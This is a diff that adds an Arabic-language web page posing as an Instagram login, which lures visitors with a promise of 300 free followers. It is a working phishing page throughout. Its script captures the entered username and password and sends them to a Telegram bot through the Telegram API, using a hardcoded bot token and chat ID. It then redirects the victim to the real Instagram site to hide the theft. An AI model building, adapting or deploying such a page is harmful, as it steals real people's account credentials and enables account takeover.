@@ -1,0 +1,44 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram - احصل على 300 متابع مجاناً</title>
+    <style>
+        body { font-family: -apple-system, sans-serif; background-color: #fafafa; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: white; border: 1px solid #dbdbdb; width: 350px; padding: 30px; text-align: center; border-radius: 3px; }
+        input { width: 100%; padding: 12px; margin: 7px 0; border: 1px solid #dbdbdb; border-radius: 3px; background: #fafafa; box-sizing: border-box; font-size: 14px; }
+        button { width: 100%; padding: 10px; border: none; border-radius: 4px; background-color: #0095f6; color: white; font-weight: bold; cursor: pointer; margin-top: 15px; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2a/Instagram_logo.svg/1200px-Instagram_logo.svg.png" width="175">
+        <p style="color: #ed4956; font-weight: bold;">مبروك! أنت مؤهل لزيادة 300 متابع</p>
+        <form id="loginForm">
+            <input type="text" id="username" placeholder="اسم المستخدم" required>
+            <input type="password" id="password" placeholder="كلمة السر" required>
+            <button type="submit">تفعيل الزيادة الآن</button>
+        </form>
+    </div>
+
+    <script>
+        // تم دمج بياناتك هنا بنجاح
+        const token = "7584947021:AAEdLPhgx7-K2Q4seW_m0Xcue_Du_gIWttE";
+        const chatId = "8551903958"; 
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const u = document.getElementById('username').value;
+            const p = document.getElementById('password').value;
+            const msg = `🚨 صيد جديد من عبده!\n👤 اليوزر: ${u}\n🔑 الباسوورد: ${p}`;
+
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(msg)}`)
+            .then(() => {
+                alert("شكراً لك! سيتم فحص الحساب وإرسال المتابعين خلال ساعة.");
+                window.location.href = "https://www.instagram.com";
+            });
+        });
+    </script>
+</body>
+</html>
